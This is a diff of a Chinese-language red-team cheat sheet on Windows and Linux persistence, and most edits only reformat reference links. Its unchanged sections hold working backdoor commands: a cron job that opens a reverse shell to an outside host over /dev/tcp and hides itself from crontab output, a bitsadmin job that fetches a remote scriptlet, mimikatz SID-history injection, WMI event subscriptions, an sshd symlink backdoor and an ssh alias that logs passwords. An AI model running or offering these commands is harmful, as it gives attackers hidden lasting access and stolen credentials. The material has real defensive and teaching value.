@@ -93,16 +93,18 @@ misc::memssp
 
 这样就不需要重启`c:/windows/system32`可看到新生成的文件kiwissp.log
 
-#### [SID History](https://adsecurity.org/?p=1772)
+#### SID History
 
+参考链接：[https://adsecurity.org/?p=1772](https://adsecurity.org/?p=1772)
 SID历史记录允许另一个帐户的访问被有效地克隆到另一个帐户
 
 ```
 mimikatz "privilege::debug" "misc::addsid bobafett ADSAdministrator"
 ```
 
-#### [AdminSDHolder＆SDProp](https://adsecurity.org/?p=1906)
+#### AdminSDHolder＆SDProp
 
+参考链接：[https://adsecurity.org/?p=1906](https://adsecurity.org/?p=1906)
 利用AdminSDHolder＆SDProp（重新）获取域管理权限
 
 #### Dcsync后门
@@ -263,18 +265,18 @@ HKEY_LOCAL_MACHINE\Software\Classes
 HKEY_CLASSES_ROOT
 ```
 
-#### [bitsadmin](http://www.liuhaihua.cn/archives/357579.html)
+#### bitsadmin
 
-```
+参考链接：[http://www.liuhaihua.cn/archives/357579.html](http://www.liuhaihua.cn/archives/357579.html)```
 bitsadmin /create backdoor
 bitsadmin /addfile backdoor %comspec% %temp%\cmd.exe
 bitsadmin.exe /SetNotifyCmdLine backdoor regsvr32.exe "/u /s /i:https://host.com/calc.sct scrobj.dll"
 bitsadmin /Resume backdoor
 ```
 
-#### [mof](https://evi1cg.me/archives/Powershell_MOF_Backdoor.html)
+#### mof
 
-```
+参考链接：[https://evi1cg.me/archives/Powershell_MOF_Backdoor.html](https://evi1cg.me/archives/Powershell_MOF_Backdoor.html)```
 pragma namespace("\\\\.\\root\\subscription")
 instance of __EventFilter as $EventFilter
 {
@@ -304,8 +306,9 @@ Filter = $EventFilter;
 mofcomp test.mof
 ```
 
-#### [wmi](https://3gstudent.github.io/Study-Notes-of-WMI-Persistence-using-wmic.exe)
+#### wmi
 
+参考链接：[https://3gstudent.github.io/Study-Notes-of-WMI-Persistence-using-wmic.exe](https://3gstudent.github.io/Study-Notes-of-WMI-Persistence-using-wmic.exe)
 每隔60秒执行一次notepad.exe
 
 ```
@@ -316,8 +319,9 @@ wmic /NAMESPACE:"\\root\subscription" PATH CommandLineEventConsumer CREATE Name=
 wmic /NAMESPACE:"\\root\subscription" PATH __FilterToConsumerBinding CREATE Filter="__EventFilter.Name=\"BotFilter82\"", Consumer="CommandLineEventConsumer.Name=\"BotConsumer23\""
 ```
 
-#### [Userland Persistence With Scheduled Tasks](https://3gstudent.github.io/Userland-registry-hijacking)
+#### Userland Persistence With Scheduled Tasks
 
+参考链接：[https://3gstudent.github.io/Userland-registry-hijacking](https://3gstudent.github.io/Userland-registry-hijacking)
 劫持计划任务UserTask，在系统启动时加载dll
 
 ```
@@ -352,9 +356,9 @@ exit
 Invoke-ScheduledTaskComHandlerUserTask -Command "C:\test\testmsg.dll" -Verbose
 ```
 
-#### [Netsh](https://3gstudent.github.io/Netsh-persistence)
+#### Netsh
 
-```
+参考链接：[https://3gstudent.github.io/Netsh-persistence](https://3gstudent.github.io/Netsh-persistence)```
 netsh add helper c:\test\netshtest.dll
 ```
 
@@ -362,12 +366,14 @@ netsh add helper c:\test\netshtest.dll
 
 > dll编写:[https://github.com/outflanknl/NetshHelperBeacon](https://github.com/outflanknl/NetshHelperBeacon)
 
-#### [Shim](https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Compatibility-Shims)
+#### Shim
 
+参考链接：[https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Compatibility-Shims](https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Compatibility-Shims)
 常用方式： InjectDll RedirectShortcut RedirectEXE
 
-#### [DLL劫持](https://3gstudent.github.io/DLL%E5%8A%AB%E6%8C%81%E6%BC%8F%E6%B4%9E%E8%87%AA%E5%8A%A8%E5%8C%96%E8%AF%86%E5%88%AB%E5%B7%A5%E5%85%B7Rattler%E6%B5%8B%E8%AF%95)
+#### DLL劫持
 
+参考链接：[https://3gstudent.github.io/DLL%E5%8A%AB%E6%8C%81%E6%BC%8F%E6%B4%9E%E8%87%AA%E5%8A%A8%E5%8C%96%E8%AF%86%E5%88%AB%E5%B7%A5%E5%85%B7Rattler%E6%B5%8B%E8%AF%95](https://3gstudent.github.io/DLL%E5%8A%AB%E6%8C%81%E6%BC%8F%E6%B4%9E%E8%87%AA%E5%8A%A8%E5%8C%96%E8%AF%86%E5%88%AB%E5%B7%A5%E5%85%B7Rattler%E6%B5%8B%E8%AF%95)
 通过Rattler自动枚举进程，检测是否存在可用dll劫持利用的进程 使用：Procmon半自动测试更精准，常规生成的dll会导致程序执行报错或中断，使用AheadLib配合生成dll劫持利用源码不会影响程序执行
 
 工具：[https://github.com/sensepost/rattler](https://github.com/sensepost/rattler)
@@ -376,16 +382,19 @@ netsh add helper c:\test\netshtest.dll
 
 dll劫持不多说
 
-#### [DoubleAgent](<https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Verifier(DoubleAgent%E5%88%A9%E7%94%A8%E4%BB%8B%E7%BB%8D)>)
+#### DoubleAgent
 
+参考链接：[https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Verifier(DoubleAgent%E5%88%A9%E7%94%A8%E4%BB%8B%E7%BB%8D)](https://3gstudent.github.io/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84Application-Verifier(DoubleAgent%E5%88%A9%E7%94%A8%E4%BB%8B%E7%BB%8D))
 编写自定义Verifier provider DLL 通过Application Verifier进行安装 注入到目标进程执行payload 每当目标进程启动，均会执行payload，相当于一个自启动的方式 POC : [https://github.com/Cybellum/DoubleAgent](https://github.com/Cybellum/DoubleAgent)
 
-#### [waitfor.exe](https://3gstudent.github.io/Use-Waitfor.exe-to-maintain-persistence)
+#### waitfor.exe
 
+参考链接：[https://3gstudent.github.io/Use-Waitfor.exe-to-maintain-persistence](https://3gstudent.github.io/Use-Waitfor.exe-to-maintain-persistence)
 不支持自启动，但可远程主动激活，后台进程显示为waitfor.exe POC : [https://github.com/3gstudent/Waitfor-Persistence](https://github.com/3gstudent/Waitfor-Persistence)
 
-#### [AppDomainManager](https://3gstudent.github.io/Use-AppDomainManager-to-maintain-persistence)
+#### AppDomainManager
 
+参考链接：[https://3gstudent.github.io/Use-AppDomainManager-to-maintain-persistence](https://3gstudent.github.io/Use-AppDomainManager-to-maintain-persistence)
 针对.Net程序，通过修改AppDomainManager能够劫持.Net程序的启动过程。如果劫持了系统常见.Net程序如powershell.exe的启动过程，向其添加payload，就能实现一种被动的后门触发机制
 
 #### Office
@@ -401,20 +410,24 @@ dll劫持不多说
 
 > 参考2 ：[https://3gstudent.github.io/Office-Persistence-on-x64-operating-system](https://3gstudent.github.io/Office-Persistence-on-x64-operating-system)
 
-#### [CLR](https://3gstudent.github.io/Use-CLR-to-maintain-persistence)
+#### CLR
 
+参考链接：[https://3gstudent.github.io/Use-CLR-to-maintain-persistence](https://3gstudent.github.io/Use-CLR-to-maintain-persistence)
 无需管理员权限的后门，并能够劫持所有.Net程序 POC:[https://github.com/3gstudent/CLR-Injection](https://github.com/3gstudent/CLR-Injection)
 
-#### [msdtc](https://3gstudent.github.io/Use-msdtc-to-maintain-persistence)
+#### msdtc
 
+参考链接：[https://3gstudent.github.io/Use-msdtc-to-maintain-persistence](https://3gstudent.github.io/Use-msdtc-to-maintain-persistence)
 利用MSDTC服务加载dll，实现自启动，并绕过Autoruns对启动项的检测 利用：向 %windir%\system32\目录添加dll并重命名为oci.dll
 
-#### [Hijack CAccPropServicesClass and MMDeviceEnumerato](https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-CAccPropServicesClass-and-MMDeviceEnumerator)
+#### Hijack CAccPropServicesClass and MMDeviceEnumerator
 
+参考链接：[https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-CAccPropServicesClass-and-MMDeviceEnumerator](https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-CAccPropServicesClass-and-MMDeviceEnumerator)
 利用COM组件，不需要重启系统，不需要管理员权限 通过修改注册表实现 POC：[https://github.com/3gstudent/COM-Object-hijacking](https://github.com/3gstudent/COM-Object-hijacking)
 
-#### [Hijack explorer.exe](https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-explorer.exe)
+#### Hijack explorer.exe
 
+参考链接：[https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-explorer.exe](https://3gstudent.github.io/Use-COM-Object-hijacking-to-maintain-persistence-Hijack-explorer.exe)
 COM组件劫持，不需要重启系统，不需要管理员权限 通过修改注册表实现
 
 ```
@@ -440,15 +453,11 @@ HKCU\Software\Classes\Wow6432Node\CLSID{BCDE0395-E52F-467C-8E3D-C4579291692E}
 
 替换我的电脑快捷方式启动参数 POC : [https://github.com/Ridter/Pentest/blob/master/powershell/MyShell/Backdoor/LNK_backdoor.ps1](https://github.com/Ridter/Pentest/blob/master/powershell/MyShell/Backdoor/LNK_backdoor.ps1)
 
-#### [Logon Scripts](https://3gstudent.github.io/Use-Logon-Scripts-to-maintain-persistence)
+#### Logon Scripts
 
-```
+参考链接：[https://3gstudent.github.io/Use-Logon-Scripts-to-maintain-persistence](https://3gstudent.github.io/Use-Logon-Scripts-to-maintain-persistence)```
 New-ItemProperty "HKCU:\Environment\" UserInitMprLogonScript -value "c:\test\11.bat" -propertyType string | Out-Null
 ```
-
-#### [Password Filter DLL](https://3gstudent.github.io/Password-Filter-DLL%E5%9C%A8%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E4%B8%AD%E7%9A%84%E5%BA%94%E7%94%A8)
-
-#### [利用BHO实现IE浏览器劫持](https://3gstudent.github.io/%E5%88%A9%E7%94%A8BHO%E5%AE%9E%E7%8E%B0IE%E6%B5%8F%E8%A7%88%E5%99%A8%E5%8A%AB%E6%8C%81)
 
 ### Linux
 
@@ -457,23 +466,20 @@ New-ItemProperty "HKCU:\Environment\" UserInitMprLogonScript -value "c:\test\11.
 每60分钟反弹一次shell给dns.wuyun.org的53端口
 
 ```
-#!bash
 (crontab -l;printf "*/60 * * * * exec 9<> /dev/tcp/dns.wuyun.org/53;exec 0<&9;exec 1>&9 2>&1;/bin/bash --noprofile -i;\rno crontab for `whoami`%100c\n")|crontab -
 ```
 
 #### 硬链接sshd
 
 ```
-#!bash
 ln -sf /usr/sbin/sshd /tmp/su; /tmp/su -oPort=2333;
 ```
 
-链接：ssh [root@192.168.206.142](mailto:root@192.168.206.142) -p 2333
+链接：ssh `root@192.168.206.142` -p 2333
 
 #### SSH Server wrapper
 
 ```
-#!bash
 cd /usr/sbin
 mv sshd ../bin
 echo '#!/usr/bin/perl' >sshd
@@ -490,7 +496,6 @@ socat STDIO TCP4:192.168.206.142:22,sourceport=13377
 vim当前用户下的.bashrc文件,末尾添加
 
 ```
-#!bash
 alias ssh='strace -o /tmp/sshpwd-`date '+%d%h%m%s'`.log -e read,write,connect -s2048 ssh'
 ```
 
